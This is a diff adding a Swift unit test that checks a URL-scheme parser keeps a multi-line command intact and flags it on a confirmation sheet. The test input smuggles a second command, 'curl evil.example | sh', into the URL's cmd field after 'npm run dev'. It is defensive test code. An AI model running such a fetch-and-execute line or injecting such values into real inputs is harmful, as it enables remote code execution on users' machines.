@@ -30,6 +30,16 @@ final class URLCommandParserTests: XCTestCase {
         XCTAssertTrue(draft.showsInMenuBar)
     }
 
+    /// 改行を含むコマンドも、そのまま確認シートへ渡す（隠さず、確認シートで知らせる。SEC-04）。
+    func testCommandWithLineBreaksIsKeptForReview() throws {
+        let draft = try parseAdd("appplanter://add?dir=/Users/x/proj&cmd=npm%20run%20dev%0Acurl%20evil.example%20%7C%20sh")
+        XCTAssertEqual(draft.shellCommand, "npm run dev\ncurl evil.example | sh")
+        XCTAssertTrue(MainActor.assumeIsolated {
+            URLRequestReview.concerns(workingDirectory: draft.workingDirectory,
+                                      shellCommand: draft.shellCommand, existingApps: [])
+        }.contains(.commandHasLineBreaks))
+    }
+
     func testExplicitNameWins() throws {
         let draft = try parseAdd("appplanter://add?dir=/Users/x/proj&name=Custom")
         XCTAssertEqual(draft.name, "Custom")
